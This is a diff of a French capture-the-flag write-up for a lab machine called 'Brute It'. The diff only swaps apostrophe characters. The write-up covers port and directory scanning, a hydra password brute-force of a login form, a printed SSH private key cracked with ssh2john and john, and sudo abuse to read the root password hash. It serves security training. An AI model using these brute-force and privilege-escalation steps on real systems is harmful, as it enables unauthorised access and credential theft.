@@ -2,10 +2,10 @@ Brute It
 
    Lien de la machine
 
-   Dans ce test, j'ai pour biut de trouver des failles de sécurité sur une
-   machine et d'essayer d'arriver à prendre le contrôle total de la
+   Dans ce test, jʼai pour biut de trouver des failles de sécurité sur une
+   machine et dʼessayer dʼarriver à prendre le contrôle total de la
    machine : être en utilisateur root. Le thème de la machine est le
-   bruteforce, c'est principalement dans le bruteforce
+   bruteforce, cʼest principalement dans le bruteforce
 
    utilisation de la commande nmap dans un premier temps on fait en sorte
    de découvrir les différents ports qui sont ouverts :
@@ -14,9 +14,9 @@ nmap -sC -sV 10.10.173.206
 
    f1754fc999430d8113c12071f37c29c3.png
 
-   Sachant que l'on est sur un site web sur une machine challenge, je fais
-   en sorte de regarder les différents onglets que l'on peut trouver sur
-   le site en bruteforce en utilisant l'utilitaire gobuster :
+   Sachant que lʼon est sur un site web sur une machine challenge, je fais
+   en sorte de regarder les différents onglets que lʼon peut trouver sur
+   le site en bruteforce en utilisant lʼutilitaire gobuster :
 gobuster dir -u http://10.10.173.206 -w /usr/share/wordlists/dirb/common.txt
 gobuster dir -u http://10.10.173.206 -w /usr/share/wordlists/dirb/common.txt
 
@@ -24,17 +24,17 @@ gobuster dir -u http://10.10.173.206 -w /usr/share/wordlists/dirb/common.txt
    6d51866963fcb219ed0cef8045ad374c.png
 
    Ensuite, on tombe sur une page donnant sur un formulaire de login. On
-   trouve dans les commentaires du code source que l'on a un utilisateurs
+   trouve dans les commentaires du code source que lʼon a un utilisateurs
    nommé admin et une personne nommée "john".
 
    Il faut donc utiliser le proxy de la suite burp pour trouver la manière
-   que l'on doit utiliser pour bruteforce le site (quels arguments pour le
-   login et le mot de passe). J'intercepte simplement la requête effectuée
-   sur le serveur afin de récupérer les éléments que l'on doit utiliser
+   que lʼon doit utiliser pour bruteforce le site (quels arguments pour le
+   login et le mot de passe). Jʼintercepte simplement la requête effectuée
+   sur le serveur afin de récupérer les éléments que lʼon doit utiliser
    pour bruteforce la page de login :
    e0c48ec7a8421a40e9791b08b93979dc.png
 
-     ici j'ai simplement essayé avec le login admin et le mot de passe
+     ici jʼai simplement essayé avec le login admin et le mot de passe
      test pour voir quelles informations étaient utilisées.
 
    donc maintenant on sait quoi utiliser dans la commande hydra.
@@ -43,10 +43,10 @@ hydra -l admin -P /usr/share/wordlists/rockyou.txt 10.10.173.206 http-post-form
 hydra -l admin -P /usr/share/wordlists/rockyou.txt 10.10.173.206 http-post-form
 "/admin/:user=^USER^&pass=^PASS^:Username or password invalid"
 
-   Ici on spécifie que l'on doit utiliser un login et un password? Pour le
+   Ici on spécifie que lʼon doit utiliser un login et un password? Pour le
    password, on doit utiliser la liste de mot et on sait que le login est
    admin (récupéré en commentaire dans la page du formulaire), ensuite, on
-   dit simplement à hydra où est ce qu'il doit les mettre dans la requête.
+   dit simplement à hydra où est ce quʼil doit les mettre dans la requête.
    On met le username dans le ^USER et le password dans le ^PASS. Ensuite,
    on définit le message qui apparaît lorsque notre couple login / mot de
    passe est incorect, ici Username or password invalid
@@ -89,7 +89,7 @@ Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2024-06-10 16:07:
 
    On a donc récupéré le mot de passe de admin : xavier
 
-   On arrive alors sur une page donnant le premier flag, ainsi qu'une clé
+   On arrive alors sur une page donnant le premier flag, ainsi quʼune clé
    RSA de ce cher John.
 ┌──(fracorbas㉿kali)-[~/Documents/VPN/oral]
 └─$     cat cleRSA
@@ -156,17 +156,17 @@ miDKAMx3K3VJpsY4aV52au5x43do6e3xyTSR7E2bfsUblzj2b+mZXrmxst+XDU6u
 x1a9TrlunTcJJZJWKrMTEL4LRWPwR0tsb25tOuUr6DP/Hr52MLaLg1yIGR81cR+W
 -----END RSA PRIVATE KEY-----
 
-   Sachant que l'on doit craquer la clé, on va utiliser john the ripper,
-   donc il faut qu'on mette la clé dans un format spécifique que
-   l'utilitaire john sait utiliser. Pour cela, j'utilisa la commande
+   Sachant que lʼon doit craquer la clé, on va utiliser john the ripper,
+   donc il faut quʼon mette la clé dans un format spécifique que
+   lʼutilitaire john sait utiliser. Pour cela, jʼutilisa la commande
    ssh2john
 
-     Car c'est une clé privée SSH, d'où le ssh2john.
+     Car cʼest une clé privée SSH, dʼoù le ssh2john.
 
 ssh2john key.rsa> key.txt
 ssh2john key.rsa> key.txt
 
-   maintenant on a ce qu'il faut pour craquer la clé.
+   maintenant on a ce quʼil faut pour craquer la clé.
 john RSAkey.txt --wordlist=/usr/share/wordlists/rockyou.txt
 john RSAkey.txt --wordlist=/usr/share/wordlists/rockyou.txt
 
@@ -174,21 +174,21 @@ john RSAkey.txt --wordlist=/usr/share/wordlists/rockyou.txt
    91f19106a6060a2ec3641f32d1157bfc.png
 
    On peut maintenant essayer de se connecter en ssh en utilisant
-   l'utilisateur john et la clé :
+   lʼutilisateur john et la clé :
    clé où on a bien sûr modifié les permissions (sinon SSH refuse de se
-   connecter sur l'hôte distant) :
+   connecter sur lʼhôte distant) :
    chmod 600 key.rsa
 
-   puis on utilise l'option -i afin de dire que l'on utilise une clé SSH
+   puis on utilise lʼoption -i afin de dire que lʼon utilise une clé SSH
    pour se connecter.
 
    ssh -i key.rsa john@10.10.170.206
    On pense bien à utiliser la clé au format de base et pas celui de john
 
-   On nous demande le mot de passe de la clé que l'on renseigne et on
+   On nous demande le mot de passe de la clé que lʼon renseigne et on
    arrive à se connecter.
 
-   Ensuite, on regarde et on voit que l'on peut utiliser la commande cat
+   Ensuite, on regarde et on voit que lʼon peut utiliser la commande cat
    sans mot de passe en sudo :
 john@bruteit:~$ sudo -l
 Matching Defaults entries for john on bruteit:
@@ -234,7 +234,7 @@ Using default input encoding: UTF-8
 Loaded 1 password hash (sha512crypt, crypt(3) $6$ [SHA512 256/256 AVX2 4x])
 Cost 1 (iteration count) is 5000 for all loaded hashes
 Will run 16 OpenMP threads
-Press 'q' or Ctrl-C to abort, almost any other key for status
+Press ʼqʼ or Ctrl-C to abort, almost any other key for status
 football         (?)
 1g 0:00:00:00 DONE (2024-06-10 16:17) 1.851g/s 3792p/s 3792c/s 3792C/s 123456..l
 overs1
@@ -246,7 +246,7 @@ Using default input encoding: UTF-8
 Loaded 1 password hash (sha512crypt, crypt(3) $6$ [SHA512 256/256 AVX2 4x])
 Cost 1 (iteration count) is 5000 for all loaded hashes
 Will run 16 OpenMP threads
-Press 'q' or Ctrl-C to abort, almost any other key for status
+Press ʼqʼ or Ctrl-C to abort, almost any other key for status
 football         (?)
 1g 0:00:00:00 DONE (2024-06-10 16:17) 1.851g/s 3792p/s 3792c/s 3792C/s 123456..l
 overs1
